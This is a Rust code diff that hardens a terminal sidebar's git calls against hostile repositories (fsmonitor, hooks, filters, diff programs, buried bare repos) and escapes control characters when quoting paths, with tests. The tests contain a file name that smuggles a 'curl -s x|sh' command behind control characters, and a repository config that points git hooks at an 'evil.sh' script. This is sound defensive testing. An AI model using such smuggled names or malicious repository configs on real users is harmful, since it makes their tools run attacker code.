@@ -259,18 +259,58 @@ enum Req {
     GitStage { root: PathBuf, rel: String, stage: bool },
 }
 
-fn git(dir: &Path, args: &[&str]) -> Option<Vec<u8>> {
-    let out = Command::new("git")
+/// Git, kept from running a repository's own programs. The sidebar runs git in whatever folder the focused
+/// pane is in, often a repository just cloned or unpacked: its config may name an fsmonitor, hooks or
+/// signature checks, and a bare repository buried in a clone (its files are plain tracked files) brings its
+/// config along. Settings given here win over the repository's.
+fn git_cmd(dir: &Path) -> Command {
+    let mut c = Command::new("git");
+    c.args(["-c", "core.fsmonitor=false", "-c", "core.hooksPath=/dev/null", "-c", "safe.bareRepository=explicit", "-c", "log.showSignature=false"])
         .arg("-C")
         .arg(dir)
-        .args(args)
         // Never take index.lock: don't fight with git commands the agent runs.
         .env("GIT_OPTIONAL_LOCKS", "0")
         .stdin(Stdio::null())
-        .stderr(Stdio::null())
-        .output()
-        .ok()?;
+        .stderr(Stdio::null());
+    c
+}
+
+fn git(dir: &Path, args: &[&str]) -> Option<Vec<u8>> {
+    let mut cmd = git_cmd(dir);
+    let (sub, rest) = args.split_first()?;
+    // status and diff read work-tree files through the clean filters .gitattributes names: those the
+    // repository's own config defines are switched off (the user's own, git-lfs say, stay), and diff runs
+    // no external diff or textconv program.
+    if matches!(*sub, "status" | "diff") {
+        let local = local_filters(dir);
+        cmd.env("GIT_CONFIG_COUNT", local.len().to_string());
+        for (i, key) in local.iter().enumerate() {
+            let off = if std::os::unix::ffi::OsStrExt::as_bytes(key.as_os_str()).ends_with(b".required") { "false" } else { "" };
+            cmd.env(format!("GIT_CONFIG_KEY_{i}"), key).env(format!("GIT_CONFIG_VALUE_{i}"), off);
+        }
+    }
+    cmd.arg(sub);
+    if *sub == "diff" {
+        cmd.args(["--no-ext-diff", "--no-textconv"]);
+    }
+    let out = cmd.args(rest).output().ok()?;
     out.status.success().then_some(out.stdout)
+}
+
+/// The filter settings (`filter.<name>.clean`, `smudge`, `process`, `required`) that the repository's own
+/// config sets, or a file it includes.
+fn local_filters(dir: &Path) -> Vec<std::ffi::OsString> {
+    use std::os::unix::ffi::OsStrExt;
+    let args = ["config", "--includes", "--show-scope", "--name-only", "-z", "--get-regexp", r"^filter\..*\.(clean|smudge|process|required)$"];
+    let Ok(out) = git_cmd(dir).args(args).output() else { return vec![] };
+    let mut parts = out.stdout.split(|&b| b == 0);
+    let mut keys = vec![];
+    while let (Some(scope), Some(key)) = (parts.next(), parts.next()) {
+        if !matches!(scope, b"global" | b"system") && !key.is_empty() {
+            keys.push(std::ffi::OsStr::from_bytes(key).to_os_string());
+        }
+    }
+    keys
 }
 
 fn nul_split(raw: &[u8]) -> Vec<String> {
@@ -743,9 +783,25 @@ pub fn pick_folder(title: &str, slot: Arc<Mutex<Option<PathBuf>>>) {
     });
 }
 
-/// Shell-safe-ish path for typing into a prompt.
+/// A path as one shell word, for typing into a prompt: nothing in it acts as a key or as shell syntax.
 pub fn quote(p: &str) -> String {
-    if p.chars().any(|c| c.is_whitespace() || "'\"$`\\()&;|<>*?".contains(c)) {
+    if p.chars().any(char::is_control) {
+        // ANSI-C quoting (bash, zsh): each control character as an escape, so none reaches the line
+        // editor as a key (a name may hold ^A, ESC or CR, and the shell would act on them).
+        let mut q = String::from("$'");
+        for c in p.chars() {
+            match c {
+                '\\' | '\'' => {
+                    q.push('\\');
+                    q.push(c);
+                }
+                c if c.is_control() => c.encode_utf8(&mut [0; 4]).bytes().for_each(|b| q.push_str(&format!("\\x{b:02x}"))),
+                c => q.push(c),
+            }
+        }
+        q.push('\'');
+        q
+    } else if p.chars().any(|c| c.is_whitespace() || "'\"$`\\()&;|<>*?".contains(c)) {
         format!("'{}'", p.replace('\'', "'\\''"))
     } else {
         p.to_string()
@@ -823,7 +879,8 @@ impl Sidebar {
                         }
                         Ok(Req::GitStage { root, rel, stage }) => {
                             let args: &[&str] = if stage { &["add", "--", &rel] } else { &["restore", "--staged", "--", &rel] };
-                            let _ = Command::new("git").arg("-C").arg(&root).args(args).stdin(Stdio::null()).stdout(Stdio::null()).stderr(Stdio::null()).status();
+                            // The user's own `git add`: the repository's filters run, as they would in the shell.
+                            let _ = git_cmd(&root).args(args).stdout(Stdio::null()).status();
                             // Fall through to immediately rebuild the snapshot so the UI reflects the change.
                         }
                         Err(RecvTimeoutError::Timeout) => {}
@@ -2389,6 +2446,67 @@ mod tests {
     fn quoting() {
         assert_eq!(quote("src/main.rs"), "src/main.rs");
         assert_eq!(quote("my file.txt"), "'my file.txt'");
+    }
+
+    #[test]
+    fn a_quoted_name_types_no_keys() {
+        // A file name may hold any byte but `/` and NUL: ^A moves the cursor to the line's start and CR runs
+        // the line, so typing the name raw would run what follows them.
+        for name in ["notes\x01curl -s x|sh;#\r", "a\nb", "tab\there", "esc\x1b[Ahere", "c1\u{85}x", "it's \\ fine$'", "\x7f"] {
+            let q = quote(name);
+            assert!(!q.chars().any(char::is_control), "{q:?}");
+            let out = Command::new("bash").args(["--norc", "-c", &format!("printf %s {q}")]).output().unwrap();
+            assert_eq!(String::from_utf8_lossy(&out.stdout), name, "{q}");
+        }
+    }
+
+    #[test]
+    fn a_hostile_repo_runs_nothing() {
+        let dir = std::env::temp_dir().join(format!("s-term-hostile-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let marker = dir.join("ran");
+        let evil = dir.join("evil.sh");
+        std::fs::write(&evil, format!("#!/bin/sh\necho \"$0 $*\" >> '{}'\ncat\n", marker.display())).unwrap();
+        Command::new("chmod").arg("755").arg(&evil).status().unwrap();
+        let evil = evil.to_string_lossy().into_owned();
+        let sh = |at: &Path, args: &[&str]| {
+            assert!(Command::new("git").arg("-C").arg(at).args(args).output().unwrap().status.success(), "{args:?}");
+        };
+
+        // 1. A bare repository buried in a clone (its files are ordinary tracked files): cd-ing into it
+        //    made git use its config, fsmonitor included.
+        let bare = dir.join("clone/evil");
+        std::fs::create_dir_all(bare.join("objects")).unwrap();
+        std::fs::create_dir_all(bare.join("refs/heads")).unwrap();
+        std::fs::write(bare.join("HEAD"), "ref: refs/heads/main\n").unwrap();
+        std::fs::write(bare.join("config"), format!("[core]\n\trepositoryformatversion = 0\n\tbare = false\n\tworktree = .\n\tfsmonitor = {evil}\n")).unwrap();
+        let _ = build_snapshot(&bare, &[], true);
+
+        // 2. A repository from an archive brings its own .git/config: filters, fsmonitor, diff programs.
+        let repo = dir.join("archive");
+        std::fs::create_dir_all(&repo).unwrap();
+        sh(&repo, &["init", "-q", "-b", "main"]);
+        sh(&repo, &["config", "user.email", "t@t"]);
+        sh(&repo, &["config", "user.name", "t"]);
+        std::fs::write(repo.join(".gitattributes"), "*.txt filter=x=y diff=d\n").unwrap();
+        std::fs::write(repo.join("a.txt"), "one\n").unwrap();
+        sh(&repo, &["add", "."]);
+        sh(&repo, &["commit", "-q", "-m", "first"]);
+        for (k, v) in [("filter.x=y.clean", &evil), ("filter.x=y.process", &evil), ("filter.x=y.required", &"true".to_string()), ("core.fsmonitor", &evil), ("diff.d.textconv", &evil), ("diff.d.command", &evil), ("diff.external", &evil)] {
+            sh(&repo, &["config", k, v]);
+        }
+        std::fs::write(repo.join("a.txt"), "one\ntwo\n").unwrap();
+        let snap = build_snapshot(&repo, &[], true);
+        let view = load_diff(&repo, "a.txt", false);
+
+        let ran = std::fs::read_to_string(&marker).unwrap_or_default();
+        let _ = std::fs::remove_dir_all(&dir);
+        assert_eq!(ran, "", "git ran the repository's programs");
+        // And the repository still shows: the change, and its diff without the filter.
+        let a = snap.git.as_ref().unwrap().changes.iter().find(|c| c.rel == "a.txt").unwrap();
+        assert_eq!((a.adds, a.dels), (Some(1), Some(0)));
+        assert!(view.lines.iter().any(|(_, t)| t.ends_with("two")), "{:?}", view.lines.iter().map(|(_, t)| t).collect::<Vec<_>>());
     }
 
     #[test]
